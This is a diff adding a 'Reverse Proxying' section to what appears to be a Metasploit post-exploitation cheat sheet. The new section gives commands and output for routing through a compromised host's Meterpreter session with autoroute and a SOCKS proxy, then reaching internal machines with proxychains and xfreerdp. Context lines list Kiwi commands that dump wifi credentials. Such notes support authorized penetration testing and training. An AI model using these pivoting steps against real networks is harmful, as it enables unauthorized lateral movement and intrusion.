@@ -98,3 +98,37 @@ Kiwi Commands
     wifi_list              List wifi profiles/creds for the current user
     wifi_list_shared       List shared wifi profiles/creds (requires SYSTEM)
 ```
+
+## Reverse Proxying
+
+Once the meterpreter session is active, we will send it to the background and switch to `multi/manage/autoroute`.
+
+This will allow us to configure through a meterpreter session a socks proxy.
+
+```
+msf exploit(multi/handler) > use multi/manage/autoroute
+msf post(multi/manage/autoroute) > set session 1
+session => 1
+msf post(multi/manage/autoroute) > exploit
+[*] Running module against CLIENT (192.168.124.10)
+[*] Searching for subnets to autoroute.
+[+] Route added to subnet 192.168.124.0/255.255.255.0 from host's routing table.
+[*] Post module execution completed
+
+msf post(multi/manage/autoroute) > use auxiliary/server/socks_proxy
+msf auxiliary(server/socks_proxy) > set SRVHOST 127.0.0.1
+SRVHOST => 127.0.0.1
+msf auxiliary(server/socks_proxy) > set version 4a
+version => 4a
+msf auxiliary(server/socks_proxy) > exploit -j
+[*] Auxiliary module running as background job 1.
+[*] Starting the SOCKS proxy server
+```
+
+> **Note**: by default the socks proxy port is 1080.
+
+Finally use proxychains to use the socks proxy from that host.
+
+```
+proxychains -q xfreerdp /v:ip /u:user /p:pass 
+```
